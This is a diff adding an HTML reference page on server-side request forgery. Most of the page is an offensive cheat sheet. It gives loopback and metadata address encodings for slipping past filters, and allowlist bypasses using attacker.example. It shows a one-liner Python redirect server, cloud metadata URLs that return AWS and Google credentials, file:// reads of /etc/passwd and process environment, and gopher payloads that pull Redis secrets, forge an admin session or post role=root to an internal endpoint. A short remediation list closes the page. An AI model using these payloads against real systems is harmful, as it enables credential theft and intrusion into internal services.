@@ -1,0 +1,241 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Server-side request forgery — Reference</title>
+<style>
+:root{
+  --bg:#0a0e14; --panel:#0f1620; --panel2:#0c121b; --code:#070b11;
+  --border:#1c2838; --text:#c9d4df; --muted:#7f8c9b; --soft:#9fb0c0;
+  --accent:#2bd4a0; --accent-d:#1f8f5f; --amber:#e0a54a; --blue:#6cb6ff;
+  --sidebar:272px;
+}
+body.light{
+  --bg:#f5f7fa; --panel:#ffffff; --panel2:#eef1f5; --code:#f4f6f9;
+  --border:#d7dde4; --text:#1b232b; --muted:#5a6672; --soft:#36424e;
+  --accent:#0f8f5f; --accent-d:#0f8f5f; --amber:#b5771a; --blue:#1769c0;
+}
+*{box-sizing:border-box}
+html{scroll-behavior:smooth}
+body{margin:0;background:var(--bg);color:var(--text);
+  font:15px/1.6 -apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,Helvetica,Arial,sans-serif;}
+code,pre{font-family:ui-monospace,SFMono-Regular,Menlo,Consolas,"Liberation Mono",monospace}
+a{color:var(--accent);text-decoration:none} a:hover{text-decoration:underline}
+
+#sidebar{position:fixed;top:0;left:0;width:var(--sidebar);height:100vh;overflow-y:auto;
+  background:var(--panel2);border-right:1px solid var(--border);padding:16px 14px 40px;}
+#sidebar .brand{font-weight:700;font-size:16px;color:var(--text);margin:2px 6px}
+#sidebar .brand span{color:var(--accent)}
+#sidebar .tag{display:block;color:var(--muted);font-size:11px;margin:0 6px 12px}
+.toolbar{display:flex;gap:6px;margin:0 2px 10px}
+.toolbar button{flex:1;background:var(--code);border:1px solid var(--border);color:var(--soft);
+  border-radius:8px;padding:7px;font-size:12px;cursor:pointer}
+.toolbar button:hover{color:var(--accent);border-color:var(--accent-d)}
+#filter{width:100%;padding:8px 10px;margin:0 0 10px;border-radius:8px;border:1px solid var(--border);
+  background:var(--code);color:var(--text);font-size:13px;outline:none}
+#filter:focus{border-color:var(--accent-d)}
+.chips{display:flex;flex-wrap:wrap;gap:5px;margin:0 2px 12px}
+.chip{background:var(--code);border:1px solid var(--border);color:var(--muted);border-radius:20px;
+  padding:3px 10px;font-size:11.5px;cursor:pointer;user-select:none}
+.chip:hover{color:var(--text)}
+.chip.on{background:#10251d;color:var(--accent);border-color:var(--accent-d)}
+body.light .chip.on{background:#e3f3ec}
+#nav a{display:block;padding:5px 10px;border-radius:7px;color:var(--soft);font-size:13.5px;border-left:2px solid transparent}
+#nav a.sub{padding-left:22px;font-size:12.5px;color:var(--muted)}
+#nav a:hover{background:var(--panel);text-decoration:none;color:var(--text)}
+#nav a.active{background:#10251d;color:var(--accent);border-left-color:var(--accent)}
+body.light #nav a.active{background:#e3f3ec}
+#nav a.hidden{display:none}
+
+main{margin-left:var(--sidebar);max-width:1000px;padding:34px 48px 120px}
+.hero{border:1px solid var(--border);background:var(--panel);border-radius:14px;padding:22px 24px;margin-bottom:28px}
+.hero h1{margin:0 0 4px;font-size:26px;color:var(--text)}
+.hero .sub{color:var(--accent);font-weight:600;font-size:14px}
+.hero .meta{color:var(--muted);font-size:12.5px;margin-top:6px}
+
+h1:not(.title){font-size:21px;color:var(--text);margin:40px 0 14px;padding-bottom:9px;border-bottom:1px solid var(--border);scroll-margin-top:20px}
+h1:not(.title)::before{content:"";display:inline-block;width:9px;height:18px;background:var(--accent);border-radius:2px;margin-right:11px;vertical-align:-3px}
+h2{font-size:16px;color:var(--text);margin:26px 0 10px;scroll-margin-top:20px}
+h3{font-size:13.5px;color:var(--accent);margin:18px 0 8px;text-transform:uppercase;letter-spacing:.6px}
+strong{color:var(--text)}
+ul,ol{padding-left:22px} li{margin:4px 0}
+
+.codewrap{position:relative;margin:12px 0}
+pre{background:var(--code);border:1px solid var(--border);border-left:3px solid var(--accent-d);
+  border-radius:10px;padding:14px 16px;overflow-x:auto;margin:0;font-size:12.6px;line-height:1.55}
+pre code{color:var(--text);white-space:pre}
+.ln{display:block}
+.c-cmt{color:var(--muted)}
+.lbl-con{color:var(--accent);font-weight:700}
+.lbl-sin{color:var(--amber);font-weight:700}
+.lbl-alt{color:var(--blue);font-weight:700}
+:not(pre)>code{background:var(--panel2);color:var(--accent);padding:2px 6px;border-radius:5px;font-size:12.5px;border:1px solid var(--border)}
+.copy{position:absolute;top:8px;right:8px;background:var(--panel);color:var(--soft);border:1px solid var(--border);
+  border-radius:7px;font-size:11px;padding:4px 9px;cursor:pointer;opacity:.5;transition:.15s}
+.codewrap:hover .copy{opacity:1}
+.copy:hover,.copy.ok{color:var(--accent);border-color:var(--accent-d)}
+
+table{border-collapse:collapse;width:100%;margin:14px 0;font-size:12.5px;display:block;overflow-x:auto}
+th{background:var(--panel2);color:var(--text);text-align:left;padding:8px 10px;border:1px solid var(--border);white-space:nowrap}
+td{padding:7px 10px;border:1px solid var(--border);color:var(--soft);vertical-align:top}
+tr:nth-child(even) td{background:var(--panel2)}
+td code{white-space:nowrap}
+
+blockquote{border-left:4px solid var(--amber);background:var(--panel2);color:var(--text);margin:14px 0;padding:10px 16px;border-radius:0 10px 10px 0}
+blockquote strong{color:var(--amber)}
+
+/* filtro por motor */
+body[class*="eng-"] .ln[data-eng]{display:none}
+body.eng-mysql .ln[data-eng="mysql"],
+body.eng-postgres .ln[data-eng="postgres"],
+body.eng-mssql .ln[data-eng="mssql"],
+body.eng-oracle .ln[data-eng="oracle"],
+body.eng-sqlite .ln[data-eng="sqlite"]{display:block}
+body[class*="eng-"] .ln.blank{display:none}
+
+#top{position:fixed;right:22px;bottom:22px;background:var(--accent);color:#06281d;border:none;width:42px;height:42px;
+  border-radius:50%;font-size:18px;cursor:pointer;display:none;box-shadow:0 6px 18px rgba(0,0,0,.4)}
+#menu{display:none}
+
+@media(max-width:860px){
+  :root{--sidebar:0px}
+  #sidebar{transform:translateX(-100%);transition:.2s;z-index:50;width:260px;box-shadow:0 0 40px rgba(0,0,0,.6)}
+  #sidebar.open{transform:none}
+  main{margin-left:0;padding:70px 20px 100px}
+  #menu{display:block;position:fixed;top:12px;left:12px;z-index:60;background:var(--panel);border:1px solid var(--border);
+    color:var(--text);border-radius:9px;padding:8px 12px;font-size:14px;cursor:pointer}
+}
+</style>
+</head>
+<body>
+<button id="menu">☰ Contents</button>
+<aside id="sidebar">
+  <div class="brand">SS<span>RF</span></div>
+  <span class="tag">SSRF reference · by filter</span>
+  <div class="toolbar">
+    <button id="theme">☀ / ☾ Theme</button>
+  </div>
+  <input id="filter" type="text" placeholder="Filter sections…" autocomplete="off">
+  <nav id="nav"></nav>
+</aside>
+<main>
+  <div class="hero">
+    <h1>Server-side request forgery — Reference</h1>
+    <div class="sub">The server fetches what you ask for. Find out what it refuses, then ask differently</div>
+  </div>
+  <div id="content">
+<p>A practical reference for finding and exploiting <strong>server-side request forgery</strong>: making a server send requests of your choosing, from its own place on the network. Use only on systems you are authorized to test. <code>ATTACKER</code> is a server you control.</p>
+<h1 id="workflow">Workflow</h1>
+<pre><code><span class="ln">1. Find every feature that takes an address: previews, imports, webhooks, avatars, feeds, PDF</span><span class="ln">   export, "upload from URL", integrations. Also addresses hidden in XML, SVG, JSON and headers.</span><span class="ln">2. Point it at your own server. Who connects? From which IP, with which User-Agent and headers?</span><span class="ln">3. Do you see the answer (full SSRF), an error that depends on it (semi-blind), or nothing (blind)?</span><span class="ln">4. Ask for the server itself: http://127.0.0.1/ and the ports you expect. Then the internal network.</span><span class="ln">5. If it refuses, find the rule: which string, which check, at which moment? Then bypass that rule.</span></code></pre>
+<h1 id="targets">What to aim at</h1>
+<table>
+<thead><tr><th>Target</th><th>Address</th><th>What you get</th></tr></thead>
+<tbody>
+<tr><td>The server itself</td><td><code>http://127.0.0.1:PORT/</code>, <code>http://localhost/</code></td><td>Admin panels and tools that trust loopback</td></tr>
+<tr><td>Internal network</td><td><code>http://10.x</code>, <code>http://172.16-31.x</code>, <code>http://192.168.x</code></td><td>Wikis, dashboards, CI, databases with web UIs</td></tr>
+<tr><td>Cloud metadata</td><td><code>http://169.254.169.254/</code></td><td>Instance credentials (see below)</td></tr>
+<tr><td>Local files</td><td><code>file:///etc/passwd</code></td><td>Source code, keys, configuration</td></tr>
+<tr><td>Services without HTTP</td><td><code>dict://</code>, <code>gopher://</code> to Redis, memcached, SMTP</td><td>Their data, sometimes code execution</td></tr>
+<tr><td>Your own server</td><td><code>http://ATTACKER/</code></td><td>Proof, the server's outgoing headers and tokens</td></tr>
+</tbody>
+</table>
+<h1 id="reaching-it">Reaching it</h1>
+<h2 id="basic">The basic case</h2>
+<pre><code><span class="ln">http://127.0.0.1/                     http://localhost:8080/admin</span><span class="ln">http://127.0.0.1:22/                  an error that differs between open and closed ports is a port scanner</span></code></pre>
+<p>Look for a map before guessing: health and status pages, error messages, <code>robots.txt</code>, JavaScript files and documentation often name internal hosts and ports.</p>
+<h2 id="schemes">Other schemes</h2>
+<p>The library behind the feature usually speaks more than HTTP.</p>
+<pre><code><span class="ln">file:///etc/passwd                     file:///proc/self/environ          file:///var/www/html/config.php</span><span class="ln">file:///proc/self/cmdline              file:///etc/hosts                  (what else is on this network?)</span><span class="ln">dict://127.0.0.1:6379/INFO             ftp://ATTACKER/x                   gopher://127.0.0.1:6379/_...</span><span class="ln">php://filter/convert.base64-encode/resource=index.php                    (PHP stream wrappers, when the code uses fopen)</span></code></pre>
+<h1 id="getting-past-filters">Getting past filters</h1>
+<h2 id="denylist">A denylist of names</h2>
+<p>If the check looks at how the address is written, write it another way. All of these are 127.0.0.1:</p>
+<pre><code><span class="ln">http://127.1/                http://127.0.1/               http://0/                 (short forms)</span><span class="ln">http://2130706433/           (decimal)                     http://0x7f000001/        (hexadecimal)</span><span class="ln">http://0177.0.0.1/           (octal)                       http://0x7f.0.0.1/        (mixed)</span><span class="ln">http://[::1]/                http://[::ffff:127.0.0.1]/    http://[0:0:0:0:0:ffff:7f00:1]/</span><span class="ln">http://127.0.0.1.nip.io/     http://localtest.me/          (public names that resolve to loopback)</span><span class="ln">http://LOCALHOST/            http://localhost./            (case, trailing dot)</span></code></pre>
+<p>169.254.169.254 is also <code>2852039166</code>, <code>0xa9fea9fe</code> and <code>[::ffff:a9fe:a9fe]</code>.</p>
+<h2 id="allowlist">An allowlist of hosts</h2>
+<p>Find out how the allowed host is compared, then build an address that satisfies the comparison and goes elsewhere.</p>
+<pre><code><span class="ln"><span class="c-cmt"># "starts with http://allowed.example"</span></span><span class="ln">http://allowed.example@127.0.0.1/                 userinfo: the real host comes after the @</span><span class="ln">http://allowed.example.attacker.example/          a longer name</span><span class="ln"><span class="c-cmt"># "contains allowed.example"</span></span><span class="ln">http://127.0.0.1/?allowed.example                 http://127.0.0.1/#allowed.example</span><span class="ln">http://attacker.example/allowed.example</span><span class="ln"><span class="c-cmt"># "ends with allowed.example"</span></span><span class="ln">http://attacker-allowed.example/                  http://127.0.0.1/x.allowed.example</span><span class="ln"><span class="c-cmt"># the parser that checks and the library that fetches disagree</span></span><span class="ln">http://127.0.0.1\@allowed.example/                http://allowed.example%2523@127.0.0.1/</span><span class="ln">http://127.0.0.1#@allowed.example/                http://allowed.example:80@127.0.0.1:8080/</span></code></pre>
+<h2 id="redirects">Redirects</h2>
+<p>A check that resolves the name and inspects the address is hard to fool, once. If the fetcher then follows redirects, the second request is never checked.</p>
+<pre><code><span class="ln"><span class="c-cmt"># on your server: any page that answers</span></span><span class="ln">HTTP/1.1 302 Found</span><span class="ln">Location: http://127.0.0.1:8158/</span><span class="ln blank">&nbsp;</span><span class="ln"><span class="c-cmt"># one-liners for that</span></span><span class="ln">python3 -c "import http.server as h;h.HTTPServer(('',8000),type('R',(h.BaseHTTPRequestHandler,),{'do_GET':lambda s:(s.send_response(302),s.send_header('Location','http://127.0.0.1/'),s.end_headers())})).serve_forever()"</span></code></pre>
+<p>Try 301, 302, 303, 307 and 308: some clients only follow some of them. A redirect can also change the scheme (<code>gopher://</code>, <code>file://</code>) when the client allows it.</p>
+<h2 id="open-redirect">An open redirect on the allowed host</h2>
+<p>When only one exact host is allowed, look for something <strong>on that host</strong> that redirects: click trackers, login <code>?next=</code>, language switchers, <code>/out?url=</code>.</p>
+<pre><code><span class="ln">http://allowed.example/out?to=http://127.0.0.1:8159/</span><span class="ln"><span class="c-cmt"># an address inside an address: encode the inner one</span></span><span class="ln">http://allowed.example/out?to=http%3A%2F%2F127.0.0.1%3A8159%2Fv1%2Fbackup%3Ftoken%3Dabc</span></code></pre>
+<h2 id="dns-tricks">DNS tricks</h2>
+<pre><code><span class="ln"><span class="c-cmt"># A name of yours that resolves to an internal address passes "is it a valid public-looking name?"</span></span><span class="ln">internal.attacker.example  A  127.0.0.1</span><span class="ln blank">&nbsp;</span><span class="ln"><span class="c-cmt"># DNS rebinding: the name answers with a public address for the check and an internal one for the fetch</span></span><span class="ln"><span class="c-cmt"># (two lookups, very short TTL). Tools: rbndr.us, singularity.</span></span></code></pre>
+<h1 id="blind">Blind SSRF</h1>
+<p>Nothing comes back. The request still happens.</p>
+<pre><code><span class="ln">1. Send it to your own server and read what arrives: source IP, User-Agent, and above all headers.</span><span class="ln">   Outgoing requests often carry secrets: Authorization, API keys, signatures, cookies.</span><span class="ln">2. Tell open from closed by time or by error text: a closed port fails at once, a filtered one hangs.</span><span class="ln">3. Aim at services where the request itself does something: an unauthenticated internal API,</span><span class="ln">   Redis through gopher, a webhook that triggers a job.</span></code></pre>
+<h1 id="cloud-metadata">Cloud metadata</h1>
+<p>Every big cloud gives its instances a metadata service at a link-local address. It is not in the private ranges that filters usually block.</p>
+<pre><code><span class="ln"><span class="c-cmt"># AWS (IMDSv1: plain GET)</span></span><span class="ln">http://169.254.169.254/latest/meta-data/</span><span class="ln">http://169.254.169.254/latest/meta-data/iam/security-credentials/            -&gt; the role name</span><span class="ln">http://169.254.169.254/latest/meta-data/iam/security-credentials/ROLE         -&gt; AccessKeyId, SecretAccessKey, Token</span><span class="ln">http://169.254.169.254/latest/user-data                                       -&gt; start-up scripts, often with secrets</span><span class="ln blank">&nbsp;</span><span class="ln"><span class="c-cmt"># Google Cloud (needs the header Metadata-Flavor: Google)</span></span><span class="ln">http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/token</span><span class="ln"><span class="c-cmt"># Azure (needs the header Metadata: true)</span></span><span class="ln">http://169.254.169.254/metadata/instance?api-version=2021-02-01</span><span class="ln"><span class="c-cmt"># DigitalOcean                    http://169.254.169.254/metadata/v1/</span></span><span class="ln"><span class="c-cmt"># Alibaba                         http://100.100.100.200/latest/meta-data/</span></span></code></pre>
+<blockquote>
+<p>IMDSv2 on AWS wants a token obtained with a PUT request and a custom header, which a plain SSRF cannot send. Where version 1 is still enabled, none of that applies.</p>
+</blockquote>
+<h1 id="other-protocols">Other protocols</h1>
+<p><code>dict://</code> and <code>gopher://</code> let an HTTP-only bug talk to services that read plain text.</p>
+<pre><code><span class="ln"><span class="c-cmt"># dict: sends one line. Handy for a first look.</span></span><span class="ln">dict://127.0.0.1:6379/INFO</span><span class="ln">dict://127.0.0.1:6379/KEYS%20*</span><span class="ln"><span class="c-cmt"># ...but curl turns every colon of that line into a space: useless for a key like app:mail:password</span></span><span class="ln blank">&nbsp;</span><span class="ln"><span class="c-cmt"># gopher: sends exactly the bytes after the first character of the path. %0D%0A is a line break.</span></span><span class="ln">gopher://127.0.0.1:6379/_GET%20app%3Amail%3Apassword%0D%0AQUIT%0D%0A</span><span class="ln">gopher://127.0.0.1:6379/_SET%20session%3Aabc%20admin%0D%0AQUIT%0D%0A</span><span class="ln blank">&nbsp;</span><span class="ln"><span class="c-cmt"># gopher can also write a whole HTTP request, with any method, headers and body</span></span><span class="ln">gopher://127.0.0.1:8080/_POST%20/admin/users%20HTTP/1.1%0D%0AHost:%20x%0D%0AContent-Length:%209%0D%0A%0D%0Arole=root</span></code></pre>
+<p>End a Redis conversation with <code>QUIT</code>, or the connection stays open until it times out. Tools such as Gopherus build these payloads for Redis, MySQL, FastCGI and SMTP.</p>
+<h1 id="remediation">Remediation</h1>
+<ul>
+<li>Decide what the feature needs to reach and allow only that: a list of hosts, or a fetching</li>
+</ul>
+<p>proxy on a network segment that cannot see anything internal.</p>
+<ul>
+<li>Allow <code>http</code> and <code>https</code> only. Disable every other scheme in the client.</li>
+<li>Resolve the name, check the resulting address against loopback, private and link-local ranges,</li>
+</ul>
+<p>and connect to <strong>that</strong> address. Check again after every redirect, or do not follow redirects.</p>
+<ul>
+<li>Do not send internal credentials on requests to addresses that users supply.</li>
+<li>Internal services need authentication of their own: "only reachable from inside" stops being</li>
+</ul>
+<p>true the day one inside machine fetches addresses for outsiders.</p>
+<ul>
+<li>In the cloud, require IMDSv2 and give instance roles the least they need.</li>
+</ul>
+  </div>
+</main>
+<button id="top" title="Top">↑</button>
+<script>
+const content=document.getElementById('content'), nav=document.getElementById('nav');
+const heads=[...content.querySelectorAll('h1,h2')];
+heads.forEach(h=>{const a=document.createElement('a');a.href='#'+h.id;a.textContent=h.textContent;
+  if(h.tagName==='H2')a.className='sub';a.dataset.id=h.id;nav.appendChild(a);});
+const links=[...nav.querySelectorAll('a')], byId={}; links.forEach(l=>byId[l.dataset.id]=l);
+const io=new IntersectionObserver(es=>es.forEach(e=>{if(e.isIntersecting){
+  links.forEach(l=>l.classList.remove('active'));const l=byId[e.target.id];
+  if(l){l.classList.add('active');l.scrollIntoView({block:'nearest'});}}}),
+  {rootMargin:'-10% 0px -80% 0px'});
+heads.forEach(h=>io.observe(h));
+
+content.querySelectorAll('pre').forEach(pre=>{
+  const w=document.createElement('div');w.className='codewrap';
+  pre.parentNode.insertBefore(w,pre);w.appendChild(pre);
+  const b=document.createElement('button');b.className='copy';b.textContent='copy';
+  b.onclick=()=>{navigator.clipboard.writeText(pre.innerText).then(()=>{
+    b.textContent='copied';b.classList.add('ok');
+    setTimeout(()=>{b.textContent='copy';b.classList.remove('ok');},1200);}).catch(()=>{});};
+  w.appendChild(b);});
+
+const f=document.getElementById('filter');
+f.addEventListener('input',()=>{const q=f.value.trim().toLowerCase();
+  links.forEach(l=>l.classList.toggle('hidden', q && !l.textContent.toLowerCase().includes(q)));});
+
+const KEY='websec-reference-theme';
+try{if(localStorage.getItem(KEY)==='light')document.body.classList.add('light');}catch(_){}
+document.getElementById('theme').onclick=()=>{
+  document.body.classList.toggle('light');
+  try{localStorage.setItem(KEY, document.body.classList.contains('light')?'light':'dark');}catch(_){}
+};
+
+const topBtn=document.getElementById('top');
+addEventListener('scroll',()=>{topBtn.style.display=scrollY>500?'block':'none';});
+topBtn.onclick=()=>scrollTo({top:0,behavior:'smooth'});
+const menu=document.getElementById('menu'), sb=document.getElementById('sidebar');
+menu.onclick=()=>sb.classList.toggle('open');
+nav.addEventListener('click',e=>{if(e.target.tagName==='A')sb.classList.remove('open');});
+</script>
+</body>
+</html>
